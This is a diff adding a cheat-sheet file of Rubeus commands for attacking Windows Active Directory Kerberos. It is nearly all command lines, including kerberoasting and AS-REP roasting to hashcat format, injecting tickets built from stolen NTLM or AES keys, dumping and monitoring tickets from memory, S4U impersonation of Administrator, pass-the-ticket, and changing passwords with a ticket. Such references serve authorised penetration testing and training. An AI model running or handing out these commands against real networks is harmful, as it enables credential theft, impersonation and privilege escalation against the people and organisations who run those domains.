@@ -1,0 +1,46 @@
+% rubeus, kerberos
+@ vars-common
+
+; Runs ON a Windows target. Not on this box — transfer Rubeus.exe
+; (github.com/GhostPack/Rubeus, compile or grab a release). Linux equivalents:
+; impacket GetNPUsers/GetUserSPNs/getST/getTGT + certipy (see ad/ad-kerberos).
+
+; ---- Roasting ----
+
+# kerberoast all SPN accounts to hashcat format
+Rubeus.exe kerberoast /format:hashcat /outfile:kerb.txt
+
+# AS-REP roast (no-preauth users)
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+
+; ---- Request / use tickets ----
+
+# ask for a TGT with an NTLM/RC4 hash and inject it (/ptt)
+Rubeus.exe asktgt /user:<user> /domain:<domain> /rc4:<ntlm_hash> /ptt
+# ask for a TGT with an AES256 key and inject it (stealthier)
+Rubeus.exe asktgt /user:<user> /domain:<domain> /aes256:<aes_key> /ptt
+
+# dump tickets from memory (needs admin for others')
+Rubeus.exe dump /nowrap
+
+# harvest/monitor TGTs as they appear (unconstrained delegation host)
+Rubeus.exe monitor /interval:5 /nowrap
+
+# extract the current host's TGT via delegation trick (no admin)
+Rubeus.exe tgtdeleg /nowrap
+
+; ---- S4U (constrained delegation / RBCD abuse) ----
+
+# S4U2self+S4U2proxy to impersonate admin to a service
+Rubeus.exe s4u /user:<computer$> /rc4:<computer_hash> /impersonateuser:Administrator /msdsspn:cifs/<target_fqdn> /ptt
+
+; ---- Pass-the-ticket / convert ----
+
+# inject a base64 or .kirbi ticket
+Rubeus.exe ptt /ticket:<base64_or_path>
+
+# triage shows all logon sessions' tickets
+Rubeus.exe triage
+
+; ---- Change password with a TGT (expired/forced) ----
+Rubeus.exe changepw /ticket:<tgt> /new:<new_password> /dc:<dc_fqdn>
